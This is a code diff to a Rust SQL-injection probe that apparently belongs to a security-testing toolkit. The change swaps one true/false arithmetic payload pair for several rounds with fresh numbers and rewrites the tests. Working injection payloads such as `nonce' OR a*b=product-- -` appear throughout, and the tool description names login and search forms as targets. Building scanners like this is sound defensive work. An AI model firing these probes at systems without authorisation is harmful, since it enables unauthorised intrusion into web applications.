@@ -1,10 +1,9 @@
 //! Confirm SQL injection at a
 //! request parameter. Fires a bare-quote error payload and a nonce arithmetic
 //! boolean pair (`z..z' OR a*b=ab-- -` vs `=ab+1`): the pair is confirmed only
-//! when the two responses differ after payload echoes are stripped, i.e. the
-//! server evaluated the arithmetic (an echo proves nothing).
+//! when the answers follow the condition each time it is asked, i.e. the
+//! server evaluated the arithmetic (an echo or a new id proves nothing).
 
-use std::collections::HashMap;
 use std::sync::{LazyLock, PoisonError};
 use std::time::Duration;
 
@@ -14,10 +13,11 @@ use rever_tools_api::utils::{ToolResult, err, ok};
 use rever_tools_http::{build_request_spec, restore_marker, send};
 use serde_json::{Value, json};
 
+use crate::answers::Rounds;
 use crate::args::{text, validate};
 use crate::common::{
-    apply_payload, encode_uri_component, form_slot_to_marker, has_marker, is_form_urlencoded,
-    pick_prime, query_has, random_nonce, url_slot_to_marker,
+    apply_payload, form_slot_to_marker, has_marker, is_form_urlencoded, pick_prime, query_has,
+    random_nonce, url_slot_to_marker,
 };
 use crate::{pretty, schema};
 
@@ -31,89 +31,11 @@ static SQL_ERROR_RE: LazyLock<Regex> = LazyLock::new(|| {
     .expect("valid")
 });
 
-/// Collapse runs of whitespace to a single space (JS `/\s+/g`).
-static WS_RE: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"\s+").expect("valid"));
-
-struct SqliCase {
-    context: &'static str,
-    payload: String,
-}
-
-struct SqliReply {
-    context: String,
-    status: u16,
-    body: String,
-    payload: String,
-}
-
-#[derive(Debug, PartialEq, Eq)]
-struct SqliOutcome {
-    sqli: bool,
-    contexts: Vec<String>,
-}
-
-/// Bare quote (error-based) + a nonce arithmetic boolean pair that differs only
-/// in the compared value (`a*b` vs `a*b+1`), so one side is true, the other false.
-fn build_sqli_cases(a: u32, b: u32, nonce: &str) -> Vec<SqliCase> {
-    let product = a * b;
-    vec![
-        SqliCase {
-            context: "error",
-            payload: format!("{nonce}'"),
-        },
-        SqliCase {
-            context: "bool-true",
-            payload: format!("{nonce}' OR {a}*{b}={product}-- -"),
-        },
-        SqliCase {
-            context: "bool-false",
-            payload: format!("{nonce}' OR {a}*{b}={}-- -", product + 1),
-        },
-    ]
-}
-
-/// Every encoding a reflected payload may come back in; stripping all of them
-/// from BOTH boolean bodies means a surviving difference is server behavior.
-fn echo_variants(p: &str) -> Vec<String> {
-    vec![
-        p.to_owned(),
-        p.replace(' ', "+"),
-        encode_uri_component(p),
-        p.replace('\'', "%27").replace(' ', "+"),
-        p.replace('\'', "&#39;"),
-        p.replace('\'', "&#x27;"),
-    ]
-}
-
-fn normalized(r: &SqliReply) -> String {
-    let mut stripped = r.body.clone();
-    for variant in echo_variants(&r.payload) {
-        stripped = stripped.split(&variant).collect::<Vec<_>>().join("");
-    }
-    format!("{}|{}", r.status, WS_RE.replace_all(&stripped, " "))
-}
-
-/// Confirmed iff a DB error signature appears, or the boolean pair differs.
-fn sqli_evaluated(replies: &[SqliReply]) -> SqliOutcome {
-    let mut by_ctx: HashMap<&str, &SqliReply> = HashMap::new();
-    for r in replies {
-        by_ctx.insert(r.context.as_str(), r);
-    }
-    let mut contexts: Vec<String> = Vec::new();
-    if let Some(e) = by_ctx.get("error")
-        && SQL_ERROR_RE.is_match(&e.body)
-    {
-        contexts.push("error".to_owned());
-    }
-    if let (Some(t), Some(f)) = (by_ctx.get("bool-true"), by_ctx.get("bool-false"))
-        && normalized(t) != normalized(f)
-    {
-        contexts.push("boolean".to_owned());
-    }
-    SqliOutcome {
-        sqli: !contexts.is_empty(),
-        contexts,
-    }
+/// A condition payload: the same text but for the compared number, so that the server has
+/// to work it out to tell the true one from the false one.
+fn condition(a: u32, b: u32, nonce: &str, pair: usize, truth: bool) -> String {
+    let miss = if truth { 0 } else { 1 + pair as u32 };
+    format!("{nonce}' OR {a}*{b}={}-- -", a * b + miss)
 }
 
 /// Snap a byte index to the nearest valid UTF-8 char boundary (up or down).
@@ -149,7 +71,7 @@ impl Tool for SqliProbe {
     fn def(&self) -> ToolDef {
         ToolDef::new(
             "sqli_probe",
-            "Confirm SQL injection at a request parameter. Fires a bare-quote payload (error-based: DB error signature in the response) and a nonce arithmetic boolean pair (`z..z' OR 2*3=6-- -` vs `=7`): the pair is confirmed only when the two responses differ after stripping payload echoes — i.e. the server evaluated the arithmetic, an echo proves nothing. Pass param=<query or form field name> and the tool marks the slot itself. Login/search form fields are the classic carriers. A positive result is data-exfiltration class; record as critical.",
+            "Confirm SQL injection at a request parameter. Fires a bare-quote payload (error-based: DB error signature in the response) and a nonce arithmetic boolean pair (`z..z' OR 2*3=6-- -` vs `=7`). When the two answers differ the pair is asked twice more with new numbers: it is confirmed only when the difference follows the condition every time, i.e. the server evaluated the arithmetic. An echo, a new id or a time proves nothing. At most 7 requests. Pass param=<query or form field name> and the tool marks the slot itself. Login/search form fields are the classic carriers. A positive result is data-exfiltration class; record as critical.",
             schema(
                 json!({
                     "requestId": { "type": "string" },
@@ -206,36 +128,55 @@ impl Tool for SqliProbe {
             }
 
             let form_body = is_form_urlencoded(&base);
-            let cases = build_sqli_cases(a, b, &nonce);
-            let mut replies: Vec<SqliReply> = Vec::with_capacity(cases.len());
-            let mut results: Vec<Value> = Vec::with_capacity(cases.len());
-            for case in &cases {
-                let variant = apply_payload(&base, &case.payload, form_body);
-                let out = send(&variant, SEND_TIMEOUT).await;
-                let status = out.status;
-                let snippet = preview(&out.body);
-                replies.push(SqliReply {
-                    context: case.context.to_owned(),
-                    status,
-                    body: out.body,
-                    payload: case.payload.clone(),
-                });
-                results.push(json!({
-                    "context": case.context,
-                    "status": status,
-                    "preview": snippet,
-                }));
+            let mut results: Vec<Value> = Vec::new();
+            let mut contexts: Vec<&str> = Vec::new();
+            let out = send(
+                &apply_payload(&base, &format!("{nonce}'"), form_body),
+                SEND_TIMEOUT,
+            )
+            .await;
+            results.push(json!({
+                "context": "error",
+                "status": out.status,
+                "preview": preview(&out.body),
+            }));
+            if SQL_ERROR_RE.is_match(&out.body) {
+                contexts.push("error");
             }
 
-            let outcome = sqli_evaluated(&replies);
-            let note = if outcome.sqli {
-                "SQL injection confirmed (error signature and/or boolean arithmetic differential) — data exfiltration class, record as critical."
+            let mut rounds = Rounds::default();
+            let mut texts = vec![(a, b, nonce)];
+            while let Some((pair, truth)) = rounds.next() {
+                // New for each pair, so that no answer can be a copy of an earlier one.
+                if texts.len() == pair {
+                    texts.push((pick_prime(), pick_prime(), random_nonce()));
+                }
+                let (a, b, nonce) = &texts[pair];
+                let payload = condition(*a, *b, nonce, pair, truth);
+                let out = send(&apply_payload(&base, &payload, form_body), SEND_TIMEOUT).await;
+                results.push(json!({
+                    "context": if truth { "bool-true" } else { "bool-false" },
+                    "status": out.status,
+                    "preview": preview(&out.body),
+                }));
+                rounds.answered(truth, &[&payload], &out);
+            }
+            let difference = rounds.verdict();
+            if difference.is_some() {
+                contexts.push("boolean");
+            }
+
+            let sqli = !contexts.is_empty();
+            let note = if sqli {
+                "SQL injection confirmed (error signature and/or an answer that followed the condition three times) — data exfiltration class, record as critical."
             } else {
-                "No DB error signature and no boolean differential; the value likely does not reach a query unsafely."
+                "No DB error signature and no answer that follows the condition; the value likely does not reach a query unsafely."
             };
             ok(pretty(&json!({
-                "sqli": outcome.sqli,
-                "contexts": outcome.contexts,
+                "sqli": sqli,
+                "contexts": contexts,
+                // The place of the answer that followed the condition.
+                "difference": difference,
                 "note": note,
                 "results": results,
             })))
@@ -247,33 +188,21 @@ impl Tool for SqliProbe {
 mod tests {
     use super::*;
 
-    fn reply(context: &str, payload: &str, body: &str, status: u16) -> SqliReply {
-        SqliReply {
-            context: context.to_owned(),
-            status,
-            body: body.to_owned(),
-            payload: payload.to_owned(),
-        }
-    }
-
     #[test]
-    fn builds_error_payload_and_boolean_arithmetic_true_false_pair() {
-        let cases = build_sqli_cases(101, 103, "zXYZz");
+    fn a_condition_differs_from_its_twin_only_in_the_compared_number() {
         assert_eq!(
-            cases.iter().map(|c| c.context).collect::<Vec<_>>(),
-            vec!["error", "bool-true", "bool-false"]
-        );
-        assert_eq!(cases[0].payload, "zXYZz'");
-        assert_eq!(
-            cases[1].payload,
-            format!("zXYZz' OR 101*103={}-- -", 101 * 103)
+            condition(101, 103, "zXYZz", 0, true),
+            "zXYZz' OR 101*103=10403-- -"
         );
         assert_eq!(
-            cases[2].payload,
-            format!("zXYZz' OR 101*103={}-- -", 101 * 103 + 1)
+            condition(101, 103, "zXYZz", 0, false),
+            "zXYZz' OR 101*103=10404-- -"
         );
-        // true/false differ only in the compared value, so same length.
-        assert_eq!(cases[1].payload.len(), cases[2].payload.len());
+        // An even and an odd miss, so that the answers cannot follow that either.
+        assert_eq!(
+            condition(101, 103, "zXYZz", 1, false),
+            "zXYZz' OR 101*103=10405-- -"
+        );
     }
 
     #[test]
@@ -285,85 +214,5 @@ mod tests {
         assert!(SQL_ERROR_RE.is_match(r#"(sqlite3.OperationalError) near "z": syntax error"#));
         assert!(!SQL_ERROR_RE.is_match("Invalid user or password"));
         assert!(!SQL_ERROR_RE.is_match("Welcome to the secure terminal"));
-    }
-
-    #[test]
-    fn confirms_error_context_when_error_reply_has_sql_signature() {
-        let cases = build_sqli_cases(101, 103, "zXYZz");
-        let (t, f) = (&cases[1], &cases[2]);
-        let out = sqli_evaluated(&[
-            reply("error", "zXYZz'", "500: ProgrammingError sql syntax", 500),
-            reply("bool-true", &t.payload, "x", 200),
-            reply("bool-false", &f.payload, "x", 200),
-        ]);
-        assert_eq!(
-            out,
-            SqliOutcome {
-                sqli: true,
-                contexts: vec!["error".to_owned()]
-            }
-        );
-    }
-
-    #[test]
-    fn confirms_boolean_context_when_true_false_replies_differ() {
-        let cases = build_sqli_cases(101, 103, "zXYZz");
-        let (t, f) = (&cases[1], &cases[2]);
-        let out = sqli_evaluated(&[
-            reply("error", "zXYZz'", "Not Found", 200),
-            reply("bool-true", &t.payload, "3 results for admin", 200),
-            reply("bool-false", &f.payload, "0 results", 200),
-        ]);
-        assert_eq!(
-            out,
-            SqliOutcome {
-                sqli: true,
-                contexts: vec!["boolean".to_owned()]
-            }
-        );
-    }
-
-    #[test]
-    fn literal_payload_reflection_alone_is_not_differential_no_false_positive() {
-        let echo = |p: &str| format!("search echoed: {p}");
-        let cases = build_sqli_cases(101, 103, "zXYZz");
-        let (t, f) = (&cases[1], &cases[2]);
-        let out = sqli_evaluated(&[
-            reply("error", "zXYZz'", "no results", 200),
-            reply("bool-true", &t.payload, &echo(&t.payload), 200),
-            reply("bool-false", &f.payload, &echo(&f.payload), 200),
-        ]);
-        assert!(!out.sqli);
-    }
-
-    #[test]
-    fn html_escaped_reflection_is_neutralized_by_echo_variant_removal() {
-        let echo = |p: &str| format!("value: {}", p.replace('\'', "&#39;"));
-        let cases = build_sqli_cases(101, 103, "zXYZz");
-        let (t, f) = (&cases[1], &cases[2]);
-        let out = sqli_evaluated(&[
-            reply("error", "zXYZz'", "ok", 200),
-            reply("bool-true", &t.payload, &echo(&t.payload), 200),
-            reply("bool-false", &f.payload, &echo(&f.payload), 200),
-        ]);
-        assert!(!out.sqli);
-    }
-
-    #[test]
-    fn negative_when_three_replies_match() {
-        let cases = build_sqli_cases(101, 103, "zXYZz");
-        let (t, f) = (&cases[1], &cases[2]);
-        let out = sqli_evaluated(&[
-            reply("error", "zXYZz'", "Invalid user or password", 401),
-            reply("bool-true", &t.payload, "Invalid user or password", 401),
-            reply("bool-false", &f.payload, "Invalid user or password", 401),
-        ]);
-        assert_eq!(
-            out,
-            SqliOutcome {
-                sqli: false,
-                contexts: vec![]
-            }
-        );
     }
 }
